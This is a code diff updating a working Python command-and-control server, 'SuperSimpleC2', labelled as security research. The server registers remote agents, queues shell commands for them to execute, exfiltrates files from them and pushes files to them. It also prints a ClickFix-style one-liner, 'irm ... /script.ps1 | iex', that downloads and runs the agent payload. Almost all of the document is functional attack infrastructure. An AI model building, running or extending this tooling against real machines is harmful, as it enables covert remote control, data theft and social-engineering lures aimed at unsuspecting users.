@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-SimpleC2 Server - Research Project
+SuperSimpleC2 Server - Research Project
 A minimal C2 server for authorized security research and detection testing.
 
 Usage:
@@ -10,8 +10,8 @@ Operator commands (interactive CLI after startup):
     agents                          List registered agents
     use <id>                        Select an agent
     exec <command>                  Run a command on the selected agent
-    upload <path_on_agent>          Exfiltrate a file FROM the agent
-    download <server_file> <dest>   Send a file TO the agent
+    download <agent_path> [save_as] Exfiltrate a file FROM the agent to server CWD
+    upload <server_file> [agent_dest] Send a file TO the agent from server
     results                         View task results from selected agent
     back                            Deselect current agent
     exit                            Shut down the server
@@ -25,6 +25,7 @@ import time
 import uuid
 import socket
 import argparse
+import base64
 from urllib.parse import urlparse
 
 # ---------------------------------------------------------------------------
@@ -32,7 +33,13 @@ from urllib.parse import urlparse
 # ---------------------------------------------------------------------------
 _agents_lock = threading.Lock()
 _agents = {}          # agent_id -> agent dict
-_uploads_dir = None
+
+_pending_uploads_lock = threading.Lock()
+_pending_uploads = {}   # task_id -> server file path (for upload: server->agent)
+
+_pending_downloads_lock = threading.Lock()
+_pending_downloads = {}  # task_id -> save path on server (for download: agent->server)
+
 _script_path = None
 
 
@@ -42,9 +49,8 @@ _script_path = None
 class C2Handler(http.server.BaseHTTPRequestHandler):
     """Handles all HTTP requests from agents and operator."""
 
-    # --- helpers -----------------------------------------------------------
     def log_message(self, fmt, *args):
-        pass  # suppress default stderr logging
+        pass
 
     def _send_json(self, code, data):
         body = json.dumps(data).encode()
@@ -93,26 +99,26 @@ class C2Handler(http.server.BaseHTTPRequestHandler):
             self._send_json(200, {"tasks": tasks})
             return
 
-        # Agent downloads a file from the server
-        if path.startswith("/api/download/"):
+        # Agent fetches a file from the server (upload: server -> agent)
+        if path.startswith("/api/serve_file/"):
             parts = path.split("/")
-            # /api/download/{agent_id}/{filename}
-            if len(parts) >= 5:
-                agent_id, filename = parts[3], parts[4]
-                filepath = os.path.join(_uploads_dir, filename)
-                if os.path.isfile(filepath):
-                    with open(filepath, "rb") as f:
-                        data = f.read()
-                    import base64
-                    b64 = base64.b64encode(data).decode()
-                    self._send_json(200, {"filename": filename, "data": b64})
-                else:
+            # /api/serve_file/{agent_id}/{task_id}/{filename}
+            if len(parts) >= 6:
+                agent_id, task_id, filename = parts[3], parts[4], parts[5]
+                with _pending_uploads_lock:
+                    filepath = _pending_uploads.pop(task_id, None)
+                if filepath is None or not os.path.isfile(filepath):
                     self._send_json(404, {"error": "file not found"})
+                    return
+                with open(filepath, "rb") as f:
+                    data = f.read()
+                b64 = base64.b64encode(data).decode()
+                self._send_json(200, {"filename": filename, "data": b64})
             else:
                 self._send_json(400, {"error": "bad request"})
             return
 
-        # List agents (optional web view)
+        # List agents
         if path == "/api/agents":
             with _agents_lock:
                 out = []
@@ -181,23 +187,34 @@ class C2Handler(http.server.BaseHTTPRequestHandler):
                 self._send_json(400, {"error": str(e)})
             return
 
-        # Agent uploads a file
-        if path.startswith("/api/upload/"):
+        # Agent sends a file to the server (download: agent -> server)
+        if path.startswith("/api/submit_file/"):
             agent_id = path.rsplit("/", 1)[-1]
             try:
-                import base64
                 data = json.loads(raw)
+                task_id = data.get("task_id", "")
                 filename = data.get("filename", "unknown")
                 file_data = base64.b64decode(data.get("data", ""))
-                filepath = os.path.join(_uploads_dir, filename)
-                with open(filepath, "wb") as f:
+
+                # Determine save path
+                save_path = None
+                with _pending_downloads_lock:
+                    if task_id in _pending_downloads:
+                        save_path = _pending_downloads.pop(task_id)
+
+                if save_path is None:
+                    save_path = os.path.join(os.getcwd(), filename)
+
+                with open(save_path, "wb") as f:
                     f.write(file_data)
+
                 with _agents_lock:
                     if agent_id in _agents:
                         _agents[agent_id]["last_seen"] = time.time()
+
                 print(
-                    f"\r[+] File from {agent_id}: {filename} "
-                    f"({len(file_data)} bytes)          "
+                    f"\r[+] File from {agent_id}: {os.path.basename(save_path)} "
+                    f"({len(file_data)} bytes) -> {save_path}          "
                 )
                 self._send_json(200, {"status": "ok"})
             except Exception as e:
@@ -215,7 +232,7 @@ def operator_cli():
     current = None
 
     print("\n" + "=" * 60)
-    print("  SimpleC2 - Operator Console")
+    print("  SuperSimpleC2 - Operator Console")
     print("  Type 'help' for available commands")
     print("=" * 60)
 
@@ -229,21 +246,19 @@ def operator_cli():
             parts = line.split()
             cmd = parts[0].lower()
 
-            # --- help -----------------------------------------------------
             if cmd == "help":
                 print(
                     """
-  agents                           List all registered agents
-  use <id>                         Select an agent to interact with
-  exec <command>                   Execute a shell command on the agent
-  upload <path_on_agent>           Exfiltrate a file FROM the agent
-  download <server_file> <dest>    Send a file TO the agent (writes to <dest>)
-  results                          View task results from selected agent
-  back                             Deselect current agent
-  exit                             Shut down the server"""
+  agents                               List all registered agents
+  use <id>                             Select an agent to interact with
+  exec <command>                       Execute a shell command on the agent
+  download <agent_path> [save_as]      Pull a file FROM the agent to server CWD
+  upload <server_file> [agent_dest]    Push a file TO the agent from server
+  results                              View task results from selected agent
+  back                                 Deselect current agent
+  exit                                 Shut down the server"""
                 )
 
-            # --- agents ---------------------------------------------------
             elif cmd == "agents":
                 with _agents_lock:
                     if not _agents:
@@ -262,7 +277,6 @@ def operator_cli():
                                 f"{a['ip']:<16} {a['user']:<16} {age}s ago"
                             )
 
-            # --- use ------------------------------------------------------
             elif cmd == "use" and len(parts) >= 2:
                 aid = parts[1]
                 with _agents_lock:
@@ -276,11 +290,9 @@ def operator_cli():
                     else:
                         print(f"Agent {aid} not found.")
 
-            # --- back -----------------------------------------------------
             elif cmd == "back":
                 current = None
 
-            # --- exec -----------------------------------------------------
             elif cmd == "exec":
                 if not current:
                     print("Select an agent first: use <id>")
@@ -296,56 +308,53 @@ def operator_cli():
                     )
                 print(f"Task {tid} queued (exec: {command})")
 
-            # --- upload (agent -> server) ---------------------------------
+            # download: agent -> server (exfiltrate)
+            elif cmd == "download":
+                if not current:
+                    print("Select an agent first: use <id>")
+                    continue
+                if len(parts) < 2:
+                    print("Usage: download <path_on_agent> [save_as]")
+                    continue
+                agent_path = parts[1]
+                save_as = parts[2] if len(parts) >= 3 else os.path.basename(agent_path)
+                if not os.path.isabs(save_as):
+                    save_as = os.path.join(os.getcwd(), save_as)
+                tid = uuid.uuid4().hex[:8]
+                with _pending_downloads_lock:
+                    _pending_downloads[tid] = save_as
+                with _agents_lock:
+                    _agents[current]["tasks"].append(
+                        {"id": tid, "type": "download", "path": agent_path}
+                    )
+                print(f"Task {tid} queued (download: {agent_path} -> {save_as})")
+
+            # upload: server -> agent (push)
             elif cmd == "upload":
                 if not current:
                     print("Select an agent first: use <id>")
                     continue
                 if len(parts) < 2:
-                    print("Usage: upload <path_on_agent>")
-                    continue
-                agent_path = line[len("upload"):].strip()
-                tid = uuid.uuid4().hex[:8]
-                with _agents_lock:
-                    _agents[current]["tasks"].append(
-                        {"id": tid, "type": "upload", "path": agent_path}
-                    )
-                print(f"Task {tid} queued (upload: {agent_path})")
-
-            # --- download (server -> agent) -------------------------------
-            elif cmd == "download":
-                if not current:
-                    print("Select an agent first: use <id>")
-                    continue
-                if len(parts) < 3:
-                    print("Usage: download <server_file> <path_on_agent>")
+                    print("Usage: upload <server_file> [agent_dest]")
                     continue
                 server_file = parts[1]
-                dest_path = line[len("download "):].split(None, 1)[1] if " " in line[len("download "):] else parts[2]
-                # check file exists
-                candidate = os.path.join(_uploads_dir, server_file)
-                if not os.path.isfile(candidate):
-                    if os.path.isfile(server_file):
-                        candidate = server_file
-                    else:
-                        print(f"File not found on server: {server_file}")
-                        continue
+                if not os.path.isabs(server_file):
+                    server_file = os.path.join(os.getcwd(), server_file)
+                if not os.path.isfile(server_file):
+                    print(f"File not found: {server_file}")
+                    continue
+                filename = os.path.basename(server_file)
+                agent_dest = parts[2] if len(parts) >= 3 else filename
                 tid = uuid.uuid4().hex[:8]
+                with _pending_uploads_lock:
+                    _pending_uploads[tid] = server_file
                 with _agents_lock:
                     _agents[current]["tasks"].append(
-                        {
-                            "id": tid,
-                            "type": "download",
-                            "filename": os.path.basename(candidate),
-                            "path": dest_path,
-                        }
+                        {"id": tid, "type": "upload", "filename": filename,
+                         "path": agent_dest}
                     )
-                print(
-                    f"Task {tid} queued "
-                    f"(download: {os.path.basename(candidate)} -> {dest_path})"
-                )
+                print(f"Task {tid} queued (upload: {server_file} -> {agent_dest})")
 
-            # --- results --------------------------------------------------
             elif cmd == "results":
                 if not current:
                     print("Select an agent first: use <id>")
@@ -363,7 +372,6 @@ def operator_cli():
                             print(result)
                         _agents[current]["results"] = []
 
-            # --- exit -----------------------------------------------------
             elif cmd in ("exit", "quit"):
                 print("Shutting down server...")
                 os._exit(0)
@@ -384,9 +392,9 @@ def operator_cli():
 # Main
 # ---------------------------------------------------------------------------
 def main():
-    global _uploads_dir, _script_path
+    global _script_path
 
-    parser = argparse.ArgumentParser(description="SimpleC2 Server")
+    parser = argparse.ArgumentParser(description="SuperSimpleC2 Server")
     parser.add_argument("--host", default="0.0.0.0", help="Bind address")
     parser.add_argument("--port", type=int, default=8443, help="Listen port")
     parser.add_argument(
@@ -397,15 +405,11 @@ def main():
     args = parser.parse_args()
 
     base_dir = os.path.dirname(os.path.abspath(__file__))
-    _uploads_dir = os.path.join(base_dir, "uploads")
-    os.makedirs(_uploads_dir, exist_ok=True)
-
     _script_path = args.script or os.path.join(base_dir, "..", "agent", "agent.ps1")
     if not os.path.isfile(_script_path):
         print(f"[!] Agent script not found at {_script_path}")
         return
 
-    # Determine local IP for display
     try:
         s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
         s.connect(("8.8.8.8", 80))
@@ -416,17 +420,15 @@ def main():
 
     httpd = http.server.HTTPServer((args.host, args.port), C2Handler)
 
-    print(f"\n[+] SimpleC2 server listening on {args.host}:{args.port}")
-    print(f"[+] Uploads directory: {_uploads_dir}")
+    print(f"\n[+] SuperSimpleC2 server listening on {args.host}:{args.port}")
+    print(f"[+] Working directory: {os.getcwd()}")
     print(f"[+] Agent script: {_script_path}")
     print(f"\n[+] ClickFix deployment command:")
     print(f"    irm http://{local_ip}:{args.port}/script.ps1 | iex")
 
-    # Run HTTP server in a daemon thread
     t = threading.Thread(target=httpd.serve_forever, daemon=True)
     t.start()
 
-    # Operator CLI runs in the main thread
     operator_cli()
 
 
